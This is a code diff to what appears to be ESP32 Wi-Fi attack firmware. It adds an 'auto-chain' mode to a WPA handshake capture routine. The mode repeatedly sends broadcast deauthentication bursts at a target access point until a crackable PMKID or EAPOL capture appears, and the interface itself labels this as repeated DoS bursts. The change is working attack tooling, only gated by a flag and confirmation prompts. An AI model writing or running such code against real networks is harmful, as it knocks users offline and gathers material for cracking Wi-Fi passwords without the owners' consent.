@@ -181,14 +181,35 @@ void handshakeCapture() {
   pane.push("ESSID " + essid);
   pane.push("BSSID " + macStr(s_targetBssid));
   pane.push("ch " + String(ch) + "  -> " + path);
-  pane.push(gFlags.allowActive ? "d=deauth burst (DoS!)" : "passive (active OFF)");
+  pane.push(gFlags.allowActive ? "d=deauth  a=auto-chain" : "passive (active OFF)");
 
-  uint32_t lastStat = 0;
+  // Auto-chain: periodically deauth until a crackable capture appears, then stop.
+  bool autoChain = false;
+  if (gFlags.allowActive && ui::confirm("Auto-chain?", "deauth until captured",
+                                        "repeated DoS bursts")) {
+    autoChain = true;
+    esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
+  }
+  uint8_t bcastA[6] = {0xFF,0xFF,0xFF,0xFF,0xFF,0xFF};
+
+  uint32_t lastStat = 0, lastAuto = 0;
   for (;;) {
     char k = ui::readKey();
     if (k == KEY_BACK) break;
 
-    // optional active nudge
+    bool captured = s_pmkid || (s_apEapol && s_staEapol);
+    if (autoChain && !captured && gFlags.allowActive && millis() - lastAuto > 3000) {
+      sendDeauthBurst(s_targetBssid, bcastA, 12);
+      esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
+      pane.push("auto-deauth x12");
+      lastAuto = millis();
+    } else if (autoChain && captured) {
+      autoChain = false;
+      pane.push("** captured - auto stop **");
+    }
+
+    // manual nudge
+    if (k == 'a' && gFlags.allowActive) { autoChain = !autoChain; pane.push(autoChain ? "auto ON" : "auto OFF"); }
     if (k == 'd') {
       if (!gFlags.allowActive) { pane.push("blocked: enable Active"); }
       else if (ui::confirm("Deauth burst",
